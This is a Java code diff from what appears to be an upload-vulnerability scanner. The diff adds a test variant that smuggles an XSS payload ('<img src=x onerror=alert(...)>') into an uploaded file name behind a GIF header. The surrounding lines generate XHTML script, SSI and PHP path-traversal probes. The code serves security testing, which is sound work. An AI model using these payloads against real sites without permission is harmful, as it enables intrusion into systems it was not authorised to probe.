@@ -192,6 +192,8 @@ public final class UploadLogic {
             id = nextId.get(); out.add(new Variant(Kind.CLIENT_SIDE, "XML with XSLT/XHTML script", "ub_" + id + ".xml", "text/xml",
                     "<?xml version=\"1.0\"?><html xmlns=\"http://www.w3.org/1999/xhtml\"><script>/*UBX" + id + "*/alert(document.domain)</script></html>",
                     "/*UBX" + id + "*/alert(document.domain)", false));
+            id = nextId.get(); out.add(new Variant(Kind.CLIENT_SIDE, FILENAME_XSS, "ub_" + id + "<img src=x onerror=alert('UBX" + id + "')>." + origExt, imgType,
+                    "GIF89a;", "<img src=x onerror=alert('UBX" + id + "')>", false));
             id = nextId.get(); out.add(new Variant(Kind.CLIENT_SIDE, "SHTML server-side include", "ub_" + id + ".shtml", "text/html",
                     "<!--#echo var=\"DOCUMENT_NAME\" -->UB<!--#echo var=\"UNSET_UB\" -->X" + id, "UB(none)X" + id, true));
         }
@@ -200,6 +202,13 @@ public final class UploadLogic {
             for (String nm : names) out.add(php(Kind.TRAVERSAL, "path traversal " + nm.replace("ub_%s.php", "…"), nm, imgType, nextId.get(), ""));
         }
         return out;
+    }
+
+    /** Label of the variant whose file name carries HTML: it is reflected (not served) and checked in the upload response itself. */
+    public static final String FILENAME_XSS = "XSS in file name";
+
+    public static boolean isFilenameXss(Variant v) {
+        return FILENAME_XSS.equals(v.label());
     }
 
     private static Variant php(Kind k, String label, String pattern, String ct, String id, String prefix) {
